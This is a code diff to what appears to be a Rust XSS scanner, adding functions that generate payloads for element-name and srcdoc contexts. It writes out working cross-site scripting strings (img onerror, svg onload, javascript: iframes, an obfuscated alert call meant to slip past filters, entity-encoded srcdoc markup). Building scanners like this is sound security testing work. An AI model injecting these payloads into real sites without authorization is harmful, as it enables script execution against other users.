@@ -52,9 +52,54 @@ fn statement_after_string(param: &Param, quote: char) -> String {
     format!("{};", closer.strip_prefix(quote).unwrap_or(closer))
 }
 
+/// An element and its attributes for a value that names one (`<{{tag}} class="…">`).
+/// Escaped markup needs no more than white space there, or a `/`. The last one is for
+/// a name that starts before the value.
+fn element_payloads(param: &Param) -> Vec<String> {
+    let call = match call(param) {
+        Some(call) if !param.case_folded => call,
+        _ => crate::payload::synthesis::REFERENCE_CALL,
+    };
+    [
+        format!("img src=x onerror={call} class={{CLASS}} x="),
+        format!("svg/onload={call}//"),
+        format!("svg onload={call} class={{CLASS}} x="),
+        format!("x onfocus={call} autofocus tabindex=0 class={{CLASS}} x="),
+        // Without the name of a dialog, and without a handler.
+        "img src=x onerror=self[`al`+`ert`](1) class={CLASS} x=".to_string(),
+        "iframe src=javascript:alert(1) class={CLASS} x=".to_string(),
+    ]
+    .map(|payload| markers::fill_markers(&payload))
+    .to_vec()
+}
+
+/// Markup for a value in a `srcdoc`, which the browser decodes before it parses it:
+/// a filter that takes or refuses a raw `<` may not know the reference.
+fn srcdoc_payloads(param: &Param, page: &str) -> Vec<String> {
+    let is_known =
+        |filter: &FilterFingerprint| filter.allowed.contains(&'<') || filter.encoded.contains(&'<');
+    let in_srcdoc = |segment: &crate::utils::html::segments::Segment| {
+        let is_srcdoc = matches!(&segment.kind, SegmentKind::AttrValue { name, .. }
+            if name.eq_ignore_ascii_case("srcdoc"));
+        let value = &page[segment.start..segment.end];
+        is_srcdoc && find_ascii_ci(value, markers::open_marker()).is_some()
+    };
+    if param.filter.as_ref().is_some_and(is_known) || !segments(page).any(|s| in_srcdoc(&s)) {
+        return Vec::new();
+    }
+    [
+        "&lt;svg onload=alert(1) class={CLASS}&gt;",
+        "&lt;svg/onload=alert(1)&gt;",
+        "&lt;iframe/src=javascript:alert(1)&gt;",
+    ]
+    .map(markers::fill_markers)
+    .to_vec()
+}
+
 /// The payloads for `param`, whose active probe `page` answers. A page that
-/// refused the probe shows nothing of it.
-pub(super) fn payloads(param: &Param, page: &str) -> Vec<String> {
+/// refused the probe shows nothing of it, but `place` may, the page of a value that
+/// it does not refuse.
+pub(super) fn payloads(param: &Param, page: &str, place: &str) -> Vec<String> {
     use crate::encoding::pipeline::EncodingStep;
     // A value that the page checks, with what has to stay in front of it.
     let steps = param.pre_encoding_pipeline.iter().flat_map(|p| &p.steps);
@@ -78,6 +123,13 @@ pub(super) fn payloads(param: &Param, page: &str) -> Vec<String> {
             }
             _ => Vec::new(),
         };
+    }
+    if copies::names_element(place) {
+        return element_payloads(param);
+    }
+    let in_srcdoc = srcdoc_payloads(param, place);
+    if !in_srcdoc.is_empty() {
+        return in_srcdoc;
     }
     let (Some(quote), Some(call)) = (script_quote(param), call(param)) else {
         return Vec::new();
